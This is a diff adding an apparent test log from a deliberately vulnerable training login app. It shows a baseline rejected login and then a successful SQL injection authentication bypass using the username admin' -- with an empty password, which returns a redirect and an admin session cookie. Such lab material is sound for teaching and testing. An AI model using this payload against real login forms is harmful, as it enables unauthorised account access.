@@ -1,0 +1,38 @@
+### [1] Baseline: wrong password is rejected
+HTTP/1.1 200 OK
+Server: Werkzeug/3.1.9 Python/3.13.5
+Date: Wed, 09 Dec 2026 11:41:55 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 1597
+Connection: close
+
+<!doctype html>
+<html lang="az">
+<head>
+  <meta charset="utf-8">
+  <title>NVPL Lab — Login (vulnerable)</title>
+  <style>
+    body { font-family: Arial, sans-serif; background:#0f172a; color:#e2e8f0;
+           display:flex; justify-content:center; align-items:center; height:100vh; margin:0; }
+    .card { background:#1e293b; padding:32px 36px; border-radius:12px; width:320px;
+            box-shadow:0 10px 30px rgba(0,0,0,.4); }
+    h1 { font-size:18px; margin:0 0 4px; }
+    .tag { color:#f87171; font-size:12px; margin:0 0 20px; }
+    label { display:block; font-size:13px; margin:12px 0 4px; }
+
+### [2] SQLi auth bypass: username=admin' --  (empty password)
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.13.5
+Date: Wed, 09 Dec 2026 11:41:55 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 207
+Location: /dashboard
+Vary: Cookie
+Set-Cookie: session=eyJyb2xlIjoiYWRtaW4iLCJ1c2VyIjoiYWRtaW4ifQ.axk-gw.ByCtpvPOuho99DMzyn6HabHmYzo; Path=/
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/dashboard">/dashboard</a>. If not, click the link.
